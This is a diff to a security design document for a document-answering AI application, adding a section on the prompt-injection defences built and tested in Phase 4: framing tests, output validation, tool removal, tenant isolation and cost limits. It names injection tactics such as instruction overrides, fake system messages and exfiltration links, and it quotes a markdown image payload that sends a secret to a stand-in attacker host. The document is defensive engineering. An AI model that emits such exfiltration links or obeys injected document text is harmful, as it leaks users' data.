@@ -87,6 +87,28 @@ Document text is **data, never instructions**. Controls, in order of importance:
    (instruction override, fake system messages, exfiltration links, "answer X regardless").
    Metric: attack success rate, tracked per release.
 
+### Implemented and tested in Phase 4
+- **Framing.** `test_injection_framing_in_prompt` and `test_document_injection_is_framed_as_data`
+  check that a document containing `</source>` or `<question>` cannot close its block,
+  open a new one or reach the system prompt. The prompt sent to the model is inspected
+  directly in the tests.
+- **Output validation** (`app/answering/validation.py`):
+  - fabricated `[S#]` ids are removed;
+  - quotes must be verbatim substrings of the cited source;
+  - an "answered" response without a valid citation is downgraded to "insufficient";
+  - uncited sentences are flagged;
+  - HTML, links, images, autolinks and reference definitions are stripped, so a model
+    tricked into emitting `![](https://attacker/?q=secret)` produces plain text.
+- **No tools** are given to the answering model, and its output is never executed or
+  fetched.
+- **Isolation in search and chat:** tested across workspaces, organisations, restricted
+  documents (with and without grants), forged `workspace_ids` and `document_ids`
+  filters, removed memberships, deleted documents, and simulated index/ACL drift. In
+  the drift case PostgreSQL hydration still refuses the chunk.
+- **Cost abuse:** per-user rate limits per route class (search, chat), a per-organisation
+  monthly token budget (`organizations.settings.monthly_token_budget`), and every LLM
+  call recorded in `usage_events`.
+
 ## 5. Secrets management
 
 - No credentials in code, images or compose files. Compose uses `${VAR:?}` so it fails if
